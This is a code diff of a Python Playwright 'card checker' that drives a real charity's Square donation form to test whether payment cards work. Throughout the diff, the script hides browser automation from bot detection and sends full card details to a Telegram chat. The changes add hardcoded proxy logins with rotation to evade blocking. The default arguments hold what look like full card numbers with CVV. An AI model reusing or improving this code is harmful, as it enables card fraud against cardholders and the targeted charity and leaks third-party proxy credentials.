@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v2 — force-click + fast-fill + bail-fast
+#  sq_fast.py — v3 — fast proxies rotation + bail on nonce fail
 # ============================================================
 
 import re, time, json, sys, asyncio
@@ -13,6 +13,25 @@ TG_CHAT_ID = "6843321125"
 SQUARE_URL = "https://www.andrewscenter.com/donate/"
 UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
+
+# 11 proxies < 8s from sq proxy test (sorted by speed)
+FAST_PROXIES = [
+    "181.177.75.83:8800:213287:jP3gx6hBPhN",
+    "175.29.135.7:5433:5K05CT880J2D:VE1MSDRGFDZB",
+    "uk-free-proxy.g-w.info:59782:meetthejack:8ohlsid7hlPenEdsAbQ",
+    "175.29.133.8:5433:799JRELTBPAE:F7BQ7D3EQSQA",
+    "181.177.72.155:8800:213287:jP3gx6hBPhN",
+    "181.177.72.113:8800:213287:jP3gx6hBPhN",
+    "154.9.131.106:45378:matwilland:T68DKKgz7c",
+    "23.188.208.26:58049:MamunBoss:Update_Verizon",
+    "179.61.252.128:21300:bryanmopo45082:LybCY3F32",
+    "181.177.75.131:8800:213287:jP3gx6hBPhN",
+    "9.236.133.23:45765:valorbotP818i:iTR3ZMI5Efw6",
+]
+
+_proxy_idx = 0
+_bad_proxies = set()
+RETRY_ON_PROXY_FAIL = 3
 
 
 def log(msg):
@@ -28,6 +47,51 @@ async def tg(text):
             )
     except Exception:
         pass
+
+
+def parse_proxy_str(s):
+    parts = s.split(":")
+    if len(parts) == 4:
+        host, port, user, pw = parts
+        return {"host": host, "port": port, "user": user, "pw": pw,
+                "url": f"http://{user}:{pw}@{host}:{port}"}
+    elif len(parts) == 2:
+        host, port = parts
+        return {"host": host, "port": port, "user": None, "pw": None,
+                "url": f"http://{host}:{port}"}
+    return None
+
+
+def to_playwright_proxy(p):
+    cfg = {"server": f"http://{p['host']}:{p['port']}"}
+    if p.get("user"):
+        cfg["username"] = p["user"]
+        cfg["password"] = p["pw"]
+    return cfg
+
+
+def next_proxy():
+    """Round-robin through FAST_PROXIES, skip bad ones."""
+    global _proxy_idx
+    for _ in range(len(FAST_PROXIES)):
+        s = FAST_PROXIES[_proxy_idx % len(FAST_PROXIES)]
+        _proxy_idx += 1
+        if s in _bad_proxies:
+            continue
+        p = parse_proxy_str(s)
+        if p:
+            return s, p
+    # all bad — reset and try again
+    _bad_proxies.clear()
+    s = FAST_PROXIES[_proxy_idx % len(FAST_PROXIES)]
+    _proxy_idx += 1
+    return s, parse_proxy_str(s)
+
+
+def mark_proxy_bad(s):
+    if s:
+        _bad_proxies.add(s)
+        log(f"marked bad: {s.split(':')[0]}:{s.split(':')[1]} (total bad: {len(_bad_proxies)})")
 
 
 async def _wait_frame(page, url_part, timeout_s, poll_ms=150):
@@ -53,15 +117,13 @@ async def _wait_child_frame(frame, name_part, timeout_s, poll_ms=150):
 
 
 async def _fill_fast(frame, selector, value):
-    """Set input value via native setter + dispatch events — no stability wait."""
     try:
         return await frame.evaluate("""([sel, val]) => {
             const el = document.querySelector(sel);
             if (!el) return false;
             try {
                 const desc = Object.getOwnPropertyDescriptor(
-                    window.HTMLInputElement.prototype, 'value'
-                );
+                    window.HTMLInputElement.prototype, 'value');
                 if (desc && desc.set) desc.set.call(el, val);
                 else el.value = val;
             } catch(e) { el.value = val; }
@@ -75,7 +137,6 @@ async def _fill_fast(frame, selector, value):
 
 
 async def _click_fast(locator, timeout=3000):
-    """Click with force=True — skip stability wait."""
     try:
         if await locator.count() == 0:
             return False
@@ -106,7 +167,12 @@ STEP3_COND = """() => {
 }"""
 
 
-async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_updates=True):
+class ProxyFail(Exception):
+    pass
+
+
+async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
+                            proxy_dict=None, tg_updates=True):
     t_start = time.time()
     timings = {}
     result = {"ok": False, "status": "ERROR", "message": "",
@@ -130,11 +196,11 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
         timings[label] = dt
         line = f"⏱ {label}: {dt}s {extra}".strip()
         log(line)
-        if tg_updates:
+        if tg_updates and dt > 2:
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check start\ncard: {card_full}")
+        await tg(f"🚀 square check\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -145,12 +211,15 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                   "--window-size=540,1170"],
         )
         try:
-            ctx = await browser.new_context(
+            ctx_kwargs = dict(
                 user_agent=UA, viewport={"width": 540, "height": 1170},
                 locale="en-US", timezone_id="America/New_York",
                 device_scale_factor=2, is_mobile=True, has_touch=True,
                 ignore_https_errors=True,
             )
+            if proxy_dict:
+                ctx_kwargs["proxy"] = proxy_dict
+            ctx = await browser.new_context(**ctx_kwargs)
             await ctx.add_init_script("""
                 Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
                 Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
@@ -192,9 +261,16 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
             page.on("response", on_response)
             await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
-            # goto
+            # goto — treat proxy errors as ProxyFail
             t0 = time.time()
-            await page.goto(target_url, wait_until="domcontentloaded", timeout=45_000)
+            try:
+                await page.goto(target_url, wait_until="domcontentloaded", timeout=45_000)
+            except Exception as e:
+                es = str(e).lower()
+                if any(k in es for k in ("proxy", "timeout", "timed out", "net::err",
+                                         "connection", "econnrefused")):
+                    raise ProxyFail(f"goto: {str(e)[:100]}")
+                raise
             await _t("goto", t0)
 
             # iframe
@@ -205,12 +281,13 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                 give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 12)
             await _t("iframe", t0)
             if not give_frame:
-                result["message"] = "GiveWP iframe not found"
-                result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ iframe not found")
-                return result
+                raise ProxyFail("iframe not found after reload")
+            result["message"] = "iframe not found"
+            result["elapsed"] = round(time.time() - t_start, 2)
+            return result
 
-            # one-time
+            # (rest of the flow)
+            # one_time
             t0 = time.time()
             for sel in ['button:has-text("One Time")', 'label:has-text("One Time")',
                         'div[role="radio"]:has-text("One Time")', 'span:has-text("One Time")']:
@@ -229,42 +306,36 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                     break
             await _t("amount", t0)
 
-            # donate click — force + verify step2
+            # donate
             t0 = time.time()
             donate_clicked = False
             for sel in ['button[type="submit"]:has-text("Donate now")',
                         'button:has-text("Donate now")']:
                 try:
                     btn = give_frame.locator(sel).first
-                    if await btn.count() > 0:
-                        if await _click_fast(btn, 3000):
-                            donate_clicked = True
-                            log(f"donate clicked via {sel}")
-                            break
+                    if await btn.count() > 0 and await _click_fast(btn, 3000):
+                        donate_clicked = True
+                        break
                 except Exception: continue
             await _t("donate_click", t0, extra=f"(ok={donate_clicked})")
             if not donate_clicked:
                 result["message"] = "donate click failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ donate click failed")
                 return result
 
-            # step2 wait
             t0 = time.time()
             step2_ok = False
             try:
                 await give_frame.wait_for_function(STEP2_COND, timeout=15_000, polling=150)
                 step2_ok = True
-            except Exception:
-                pass
+            except Exception: pass
             await _t("step2_wait", t0, extra=f"(ok={step2_ok})")
             if not step2_ok:
-                result["message"] = "step2 not reached (donate click may have failed)"
+                result["message"] = "step2 not reached"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ step2 not reached — bailing")
                 return result
 
-            # name/email — fast fill
+            # name/email
             t0 = time.time()
             for sel, val in [('input[name="firstName"]', first_name),
                              ('input[name="lastName"]', last_name),
@@ -272,38 +343,33 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                 await _fill_fast(give_frame, sel, val)
             await _t("name_fill", t0)
 
-            # continue click
+            # continue
             t0 = time.time()
             cont_clicked = False
             for sel in ['button[type="submit"]:has-text("Continue")',
                         'button:has-text("Continue")']:
                 try:
                     btn = give_frame.locator(sel).first
-                    if await btn.count() > 0:
-                        if await _click_fast(btn, 3000):
-                            cont_clicked = True
-                            break
+                    if await btn.count() > 0 and await _click_fast(btn, 3000):
+                        cont_clicked = True
+                        break
                 except Exception: continue
             await _t("continue_click", t0, extra=f"(ok={cont_clicked})")
             if not cont_clicked:
                 result["message"] = "continue click failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ continue click failed")
                 return result
 
-            # step3 wait
             t0 = time.time()
             step3_ok = False
             try:
                 await give_frame.wait_for_function(STEP3_COND, timeout=15_000, polling=150)
                 step3_ok = True
-            except Exception:
-                pass
+            except Exception: pass
             await _t("step3_wait", t0, extra=f"(ok={step3_ok})")
             if not step3_ok:
                 result["message"] = "step3 not reached"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ step3 not reached — bailing")
                 return result
 
             # address
@@ -346,10 +412,9 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
             if not card_frame:
                 result["message"] = "card iframe not found"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ card iframe not found")
                 return result
 
-            # card fill — focus via evaluate, type via keyboard
+            # card fill
             t0 = time.time()
 
             async def _focus_and_type(selector, value, delay=30):
@@ -376,7 +441,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
             await _focus_and_type('#postalCode', zip_code)
             await _t("card_type", t0)
 
-            # nonce wait
+            # nonce wait — BAIL if fails
             t0 = time.time()
             nonce_ok = False
             try:
@@ -394,9 +459,15 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                     return null;
                 }""")
                 if val: captured["nonce"] = val
-            except Exception:
-                pass
+            except Exception: pass
             await _t("nonce_wait", t0, extra=f"(ok={nonce_ok})")
+
+            if not nonce_ok:
+                result["message"] = "nonce not generated (card validation failed)"
+                result["elapsed"] = round(time.time() - t_start, 2)
+                if tg_updates:
+                    await tg(f"❌ nonce fail — bailing ({result['elapsed']}s)")
+                return result
 
             # submit
             t0 = time.time()
@@ -405,16 +476,14 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
                         'button:has-text("Donate now")', 'button[type="submit"]']:
                 try:
                     btn = give_frame.locator(sel).first
-                    if await btn.count() > 0:
-                        if await _click_fast(btn, 3000):
-                            submitted = True
-                            break
+                    if await btn.count() > 0 and await _click_fast(btn, 3000):
+                        submitted = True
+                        break
                 except Exception: continue
             await _t("submit", t0, extra=f"(ok={submitted})")
             if not submitted:
-                result["message"] = "submit button not found"
+                result["message"] = "submit failed"
                 result["elapsed"] = round(time.time() - t_start, 2)
-                if tg_updates: await tg("❌ submit failed")
                 return result
 
             # response
@@ -480,9 +549,34 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL, tg_up
             except Exception: pass
 
 
+async def check_with_rotation(card_full, tg_updates=True):
+    """Try check_square_fast up to RETRY_ON_PROXY_FAIL times with different proxies."""
+    last = None
+    for attempt in range(1, RETRY_ON_PROXY_FAIL + 1):
+        pstr, p = next_proxy()
+        log(f"attempt {attempt}/{RETRY_ON_PROXY_FAIL} — proxy {pstr.split(':')[0]}:{pstr.split(':')[1]}")
+        try:
+            res = await check_square_fast(card_full, proxy_dict=to_playwright_proxy(p),
+                                          tg_updates=tg_updates)
+            return res
+        except ProxyFail as e:
+            log(f"proxy fail: {e}")
+            mark_proxy_bad(pstr)
+            last = {"ok": False, "status": "ERROR", "message": f"proxy fail: {str(e)[:100]}",
+                    "card": card_full, "elapsed": 0.0, "timings": {}}
+            continue
+        except Exception as e:
+            log(f"attempt {attempt} exc: {type(e).__name__}: {e}")
+            last = {"ok": False, "status": "ERROR", "message": f"{type(e).__name__}: {str(e)[:100]}",
+                    "card": card_full, "elapsed": 0.0, "timings": {}}
+            continue
+    return last or {"ok": False, "status": "ERROR", "message": "all attempts failed",
+                    "card": card_full, "elapsed": 0.0, "timings": {}}
+
+
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "5449280103025025|09|2029|376"
-    res = await check_square_fast(card, debug=True, tg_updates=True)
+    card = sys.argv[1] if len(sys.argv) > 1 else "4283322107848317|06|2028|549"
+    res = await check_with_rotation(card, tg_updates=True)
     print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
     print("[TIMINGS]:", flush=True)
     for k, v in sorted(res["timings"].items(), key=lambda x: -x[1]):
